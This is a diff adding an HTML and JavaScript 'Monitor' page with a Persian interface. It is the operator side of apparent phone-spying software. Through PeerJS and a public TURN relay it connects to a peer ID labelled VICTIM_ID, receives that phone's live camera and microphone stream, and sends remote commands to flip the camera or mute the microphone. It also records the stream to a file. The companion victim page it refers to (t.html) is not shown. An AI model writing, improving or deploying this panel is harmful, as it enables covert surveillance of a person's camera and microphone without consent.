@@ -1,0 +1,78 @@
+<!doctype html>
+<html lang="fa"><head>
+<meta charset="utf-8"><title>Monitor</title>
+<style>
+body{margin:0;background:#0b0d10;color:#c9d1d9;font:14px system-ui}
+#bar{display:flex;gap:8px;align-items:center;padding:10px;flex-wrap:wrap}
+button{background:#21262d;color:#c9d1d9;border:1px solid #30363d;border-radius:6px;
+       padding:8px 14px;cursor:pointer;font:inherit}
+#st{opacity:.7}
+video{width:100%;max-height:calc(100vh - 80px);background:#000;display:block}
+</style></head><body>
+
+<div id="bar">
+  <button id="connect">اتصال به گوشی</button>
+  <button id="flip">چرخش دوربین</button>
+  <button id="mute">میکروفون</button>
+  <button id="rec">ضبط</button>
+  <span id="st">آماده</span>
+</div>
+<video id="v" autoplay playsinline controls></video>
+<audio id="a" autoplay></audio>
+
+<script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
+<script>
+const VICTIM_ID = 'tap-7f3k9xq2fdrewr22r323r2werwfs';   /* دقیقاً مثل t.html */
+const OP_ID     = 'op-9m2v8p4qewr2434tgfdrw34t34';    /* دقیقاً مثل t.html */
+
+const peer = new Peer(OP_ID, { config: { iceServers: [
+  { urls: 'stun:stun.l.google.com:19302' },
+  { urls: 'turn:staticauth.openrelay.metered.ca:80',
+    username: 'openrelayproject', credential: 'openrelayproject' }
+]}});
+
+const v = document.getElementById('v');
+const a = document.getElementById('a');
+const st = document.getElementById('st');
+let conn = null, rec = null, chunks = [];
+
+peer.on('open', () => { st.textContent = 'پنل آماده — منتظر تماس گوشی'; });
+
+peer.on('call', c => {
+  c.answer();
+  c.on('stream', s => {
+    v.srcObject = s;
+    a.srcObject = new MediaStream(s.getAudioTracks());
+    st.textContent = 'دریافت تصویر ✅';
+  });
+});
+
+document.getElementById('connect').onclick = () => {
+  const c = peer.connect(VICTIM_ID, { reliable: true });
+  c.on('open', () => { conn = c; st.textContent = 'کنترل وصل شد ✅'; });
+  c.on('error', () => st.textContent = 'گوشی در دسترس نیست');
+};
+
+document.getElementById('flip').onclick = () => conn && conn.send('flip');
+document.getElementById('mute').onclick = () => conn && conn.send('mute');
+
+document.getElementById('rec').onclick = () => {
+  if (rec) return rec.stop();
+  const tracks = [
+    ...(v.srcObject ? v.srcObject.getVideoTracks() : []),
+    ...(a.srcObject ? a.srcObject.getAudioTracks() : [])
+  ];
+  if (!tracks.length) return;
+  rec = new MediaRecorder(new MediaStream(tracks), { mimeType: 'video/webm;codecs=vp8,opus' });
+  chunks = [];
+  rec.ondataavailable = e => chunks.push(e.data);
+  rec.onstop = () => {
+    const url = URL.createObjectURL(new Blob(chunks, { type: 'video/webm' }));
+    const link = document.createElement('a');
+    link.href = url; link.download = 'capture.webm'; link.click();
+    rec = null; st.textContent = 'ضبط ذخیره شد';
+  };
+  rec.start(2000);
+  st.textContent = 'در حال ضبط…';
+};
+</script></body></html>
